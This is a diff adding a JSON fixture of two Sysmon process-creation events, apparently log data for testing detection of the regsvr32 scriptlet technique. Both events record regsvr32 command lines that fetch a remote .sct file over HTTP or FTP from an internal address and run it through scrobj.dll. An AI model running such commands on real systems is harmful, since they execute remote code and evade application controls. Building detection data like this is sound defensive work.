@@ -1,0 +1,18 @@
+[
+  {
+    "EventID": 1,
+    "Computer": "LR-WS01.lotus.internal",
+    "Image": "C:\\Windows\\System32\\regsvr32.exe",
+    "CommandLine": "regsvr32.exe /s /n /u /i:http://10.20.40.10/a.sct scrobj.dll",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "OriginalFileName": "REGSVR32.EXE"
+  },
+  {
+    "EventID": 1,
+    "Computer": "LR-WS01.lotus.internal",
+    "Image": "C:\\Windows\\System32\\regsvr32.exe",
+    "CommandLine": "regsvr32 /s /i:ftp://10.20.40.10/a.sct scrobj.dll",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "OriginalFileName": "REGSVR32.EXE"
+  }
+]
